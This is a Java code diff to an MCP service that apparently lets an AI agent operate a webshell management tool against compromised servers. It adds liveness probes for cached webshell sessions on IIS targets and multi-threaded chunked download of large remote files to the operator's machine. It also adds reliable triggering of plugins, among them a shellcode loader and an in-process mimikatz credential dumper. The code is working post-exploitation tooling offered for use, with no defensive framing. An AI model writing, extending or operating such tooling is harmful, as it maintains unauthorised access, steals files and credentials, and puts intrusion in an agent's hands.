@@ -1895,9 +1895,15 @@ public class McpService implements Plugin, McpServerBootstrap.RouteDelegate {
         try {
             ShellEntity sh = shellCache.get(sid);
             if (sh != null && sh.getPayloadModule() != null) {
-                if (!forceAuto && (encOverride == null || encOverride.equalsIgnoreCase(safeEncoding(sh.getEncoding())))) {
+                boolean encOk = !forceAuto && (encOverride == null
+                        || encOverride.equalsIgnoreCase(safeEncoding(sh.getEncoding())));
+                if (encOk && probeCachedSession(sh)) {
                     return sh;
                 }
+                // 缓存里的 payload 带着上一次的 sessionId。目标端 w3wp 一回收，
+                // 静态 sessionTable 就没了，payload 对非 test 请求直接 return 空响应，
+                // 表现为所有工具「静默无输出」。这里每次取缓存都先 test 一下：
+                // 正常时 test 会顺手刷新 sessionId，失败就丢掉缓存重新初始化。
                 closeShell(sid);
             }
             sh = getShell(a);
@@ -1923,6 +1929,20 @@ public class McpService implements Plugin, McpServerBootstrap.RouteDelegate {
             return sh;
         } finally {
             shellCache.unlockShell(sid);
+        }
+    }
+
+    /**
+     * \u6821\u9a8c\u7f13\u5b58 ShellEntity \u7684 payload \u4f1a\u8bdd\u662f\u5426\u8fd8\u6d3b\u7740\u3002
+     * test() \u5728 CSharp/Java payload \u91cc\u90fd\u4f1a\u8fd4\u56de\u5e76\u5199\u5165\u65b0\u7684 sessionId\uff0c\u76f8\u5f53\u4e8e\u4e00\u6b21\u4f4e\u8c03\u7684\u5fc3\u8df3\uff1b
+     * \u76ee\u6807\u7aef sessionTable \u4e22\u5931\uff08IIS \u56de\u6536/worker \u66f4\u6362\uff09\u65f6\u8fd4\u56de false\uff0c\u8c03\u7528\u65b9\u4f1a\u91cd\u5efa\u3002
+     */
+    private boolean probeCachedSession(ShellEntity sh) {
+        try {
+            Payload pl = sh.getPayloadModule();
+            return pl != null && pl.test();
+        } catch (Throwable t) {
+            return false;
         }
     }
 
@@ -2786,6 +2806,8 @@ public class McpService implements Plugin, McpServerBootstrap.RouteDelegate {
     }
 
     // --- Download remote file directly to local (server writes) ---
+    // 超过 onceBigFileDownloadByteNum（默认 1MB）时走 bigFileDownload 分块写入，
+    // 避免整文件一个响应听在内存里（数百 MB 会撞超时/内存）。
     private String fileDownloadLocal(Map<String, Object> a) {
         String remotePath = (String) a.get("remotePath");
         String localPath = (String) a.get("localPath");
@@ -2794,10 +2816,106 @@ public class McpService implements Plugin, McpServerBootstrap.RouteDelegate {
         try {
             ShellEntity sh = getShellInit(a);
             Payload pl = sh.getPayloadModule();
-            byte[] data = pl.downloadFile(remotePath);
-            if (data == null || data.length == 0) throw McpToolException.notFound("\u4e0b\u8f7d\u5931\u8d25: \u8fdc\u7a0b\u6587\u4ef6\u4e3a\u7a7a\u6216\u4e0d\u5b58\u5728");
             java.nio.file.Path parent = safeLocal.getParent();
             if (parent != null && !java.nio.file.Files.exists(parent)) java.nio.file.Files.createDirectories(parent);
+
+            long size = -1L;
+            try { size = pl.getFileSize(remotePath); } catch (Exception ignored) { }
+            int chunk = sh.getOnceBigFileDownloadByteNum();
+            if (chunk <= 0) chunk = 1048576;
+
+            if (size > chunk) {
+                int threads = sh.getBigFileDownloadThreadNum();
+                if (threads <= 0) threads = 5;
+                if (threads > 16) threads = 16;
+                final long total = size;
+                final int chunkSize = chunk;
+                final long chunkCount = (total + chunkSize - 1) / chunkSize;
+                final java.util.concurrent.atomic.AtomicLong cursor = new java.util.concurrent.atomic.AtomicLong(0);
+                final java.util.concurrent.atomic.AtomicLong done = new java.util.concurrent.atomic.AtomicLong(0);
+                final java.util.concurrent.atomic.AtomicReference<Exception> err =
+                        new java.util.concurrent.atomic.AtomicReference<Exception>();
+                final McpTaskManager.ExecutionContext taskCtx = McpTaskManager.currentContext();
+                final java.io.RandomAccessFile raf = new java.io.RandomAccessFile(safeLocal.toFile(), "rw");
+                raf.setLength(total);
+                final java.nio.channels.FileChannel fc = raf.getChannel();
+                java.util.List<Thread> workers = new java.util.ArrayList<Thread>();
+                for (int i = 0; i < threads; i++) {
+                    Thread worker = new Thread(new Runnable() {
+                        public void run() {
+                            while (err.get() == null) {
+                                if (taskCtx != null && taskCtx.isCancelled()) {
+                                    err.compareAndSet(null, new java.io.IOException("下载已取消"));
+                                    return;
+                                }
+                                long idx = cursor.getAndIncrement();
+                                if (idx >= chunkCount) {
+                                    return;
+                                }
+                                long off = idx * chunkSize;
+                                int want = (int) Math.min((long) chunkSize, total - off);
+                                int attempts = 0;
+                                while (true) {
+                                    byte[] part = null;
+                                    try {
+                                        part = pl.bigFileDownload(remotePath, off, want);
+                                    } catch (Exception e) {
+                                        part = null;
+                                    }
+                                    if (part != null && part.length > 0) {
+                                        try {
+                                            synchronized (fc) {
+                                                fc.position(off);
+                                                fc.write(java.nio.ByteBuffer.wrap(part));
+                                            }
+                                        } catch (Exception we) {
+                                            err.compareAndSet(null, we);
+                                            return;
+                                        }
+                                        long d = done.addAndGet(part.length);
+                                        if (taskCtx != null) {
+                                            taskCtx.reportProgress((double) d, (double) total,
+                                                    "downloaded " + d + "/" + total + " bytes");
+                                        }
+                                        break;
+                                    }
+                                    if (++attempts > 3) {
+                                        err.compareAndSet(null, new java.io.IOException(
+                                                "\u5206\u5757\u4e0b\u8f7d\u5931\u8d25 offset=" + off + "/" + total));
+                                        return;
+                                    }
+                                    try { Thread.sleep(300L * attempts); } catch (InterruptedException ie) {
+                                        Thread.currentThread().interrupt();
+                                        return;
+                                    }
+                                }
+                            }
+                        }
+                    }, "mcp-download-" + i);
+                    workers.add(worker);
+                    worker.start();
+                }
+                for (Thread worker : workers) {
+                    try { worker.join(); } catch (InterruptedException ie) {
+                        Thread.currentThread().interrupt();
+                        throw new java.io.IOException("\u4e0b\u8f7d\u88ab\u4e2d\u65ad");
+                    }
+                }
+                try { fc.close(); } catch (Exception ignored) { }
+                try { raf.close(); } catch (Exception ignored) { }
+                Exception failure = err.get();
+                if (failure != null) {
+                    throw failure;
+                }
+                if (done.get() != total) {
+                    throw new java.io.IOException("\u4e0b\u8f7d\u4e0d\u5b8c\u6574: " + done.get() + "/" + total);
+                }
+                return "\u4e0b\u8f7d\u6210\u529f! " + total + " bytes -> " + safeLocal
+                        + " (chunked " + chunkSize + "B x " + threads + " threads)";
+            }
+
+            byte[] data = pl.downloadFile(remotePath);
+            if (data == null || data.length == 0) throw McpToolException.notFound("\u4e0b\u8f7d\u5931\u8d25: \u8fdc\u7a0b\u6587\u4ef6\u4e3a\u7a7a\u6216\u4e0d\u5b58\u5728");
             java.nio.file.Files.write(safeLocal, data);
             return "\u4e0b\u8f7d\u6210\u529f! " + data.length + " bytes -> " + safeLocal;
         } catch (McpToolException mte) { throw mte; }
@@ -4105,6 +4223,17 @@ public class McpService implements Plugin, McpServerBootstrap.RouteDelegate {
         return null;
     }
 
+    private Object findFieldValue(Object owner, String name) {
+        java.lang.reflect.Field f = findFieldOf(owner.getClass(), name);
+        if (f == null) return null;
+        try {
+            f.setAccessible(true);
+            return f.get(owner);
+        } catch (Throwable t) {
+            return null;
+        }
+    }
+
     private boolean setFieldValue(Object owner, String name, Object value) throws Exception {
         java.lang.reflect.Field f = findFieldOf(owner.getClass(), name);
         if (f == null) return false;
@@ -4143,6 +4272,16 @@ public class McpService implements Plugin, McpServerBootstrap.RouteDelegate {
             sb.append('\n');
         }
         return sb.toString();
+    }
+
+    /** asyncClick 的按钮处理器线程是否还活着（GuardedClickListener 固定命名 gsl5-click）。 */
+    private boolean hasLiveClickThread() {
+        for (Thread t : Thread.getAllStackTraces().keySet()) {
+            if (t.isAlive() && "gsl5-click".equals(t.getName())) {
+                return true;
+            }
+        }
+        return false;
     }
 
     private String collectPluginOutput(Object plugin) {
@@ -4216,21 +4355,58 @@ public class McpService implements Plugin, McpServerBootstrap.RouteDelegate {
             if (handler == null) throw new RuntimeException("插件无 *ButtonClick 方法, 请显式传 action");
         }
         handler.setAccessible(true);
-        try {
-            handler.invoke(plugin, new Object[]{ null });
-        } catch (java.lang.reflect.InvocationTargetException ite) {
-            Throwable c = ite.getCause() != null ? ite.getCause() : ite;
-            throw new RuntimeException("插件执行异常: " + c.getClass().getName() + ": " + c.getMessage());
+        // 优先「真的点按钮」：子类常在 init 里把父类按钮的监听器替换成自己的分发逻辑
+        // （如 csharp ShellcodeLoader 的 Run 被换成 onRun，Inline 模式只在监听器里）。
+        // 直接反射调用父类 xxxButtonClick 会绕过这段逻辑，表现为点了没反应。
+        boolean clicked = false;
+        if (handler.getName().endsWith("ButtonClick")) {
+            String buttonField = handler.getName().substring(0, handler.getName().length() - "Click".length());
+            Object btn = findFieldValue(plugin, buttonField);
+            if (btn instanceof javax.swing.AbstractButton
+                    && ((javax.swing.AbstractButton) btn).getActionListeners().length > 0) {
+                final javax.swing.AbstractButton button = (javax.swing.AbstractButton) btn;
+                javax.swing.SwingUtilities.invokeAndWait(new Runnable() {
+                    public void run() { button.doClick(); }
+                });
+                clicked = true;
+            }
+        }
+        if (!clicked) {
+            try {
+                handler.invoke(plugin, new Object[]{ null });
+            } catch (java.lang.reflect.InvocationTargetException ite) {
+                Throwable c = ite.getCause() != null ? ite.getCause() : ite;
+                throw new RuntimeException("插件执行异常: " + c.getClass().getName() + ": " + c.getMessage());
+            }
+        } else {
+            // ApplicationContext.asyncClick=true 时 GuardedClickListener 把 handler 丢到
+            // "gsl5-click" 线程，doClick 立刻返回。不等它结束就快照，会读到点击前的旧文本
+            // （静态字段非空时 1.2 秒就判"稳定"），插件输出整个丢失。
+            long clickDeadline = System.currentTimeMillis() + waitMs;
+            while (System.currentTimeMillis() < clickDeadline && hasLiveClickThread()) {
+                McpTaskManager.checkCancelledNow();
+                Thread.sleep(200L);
+            }
         }
         String last = collectPluginOutput(plugin);
         int stable = 0;
-        long deadline = System.currentTimeMillis() + waitMs;
+        long clickAt = System.currentTimeMillis();
+        long deadline = clickAt + waitMs;
         while (System.currentTimeMillis() < deadline && stable < 3) {
             McpTaskManager.checkCancelledNow();
             Thread.sleep(400);
             String now = collectPluginOutput(plugin);
-            if (now.equals(last)) stable++;
-            else {
+            // 异步插件（potato_tool 的进程内 mimikatz 等）点完按钮只是下发任务：
+            //  1) 下发前要上传 memfile / 做预检，result 区是空的，这时候文本"没变"
+            //     不代表完成，给 10 秒宽限期；
+            //  2) 任务跑起来后输出里有 state=running，必须一直等到状态变化。
+            boolean asyncRunning = now.contains("state=running") || now.contains("state=pending");
+            boolean emptyInGrace = now.trim().isEmpty()
+                    && System.currentTimeMillis() - clickAt < 10000L;
+            if (now.equals(last)) {
+                if (asyncRunning || emptyInGrace) stable = 0;
+                else stable++;
+            } else {
                 stable = 0;
                 if (now.length() > last.length()) {
                     McpTaskManager.emitOutput(now.substring(last.length()));
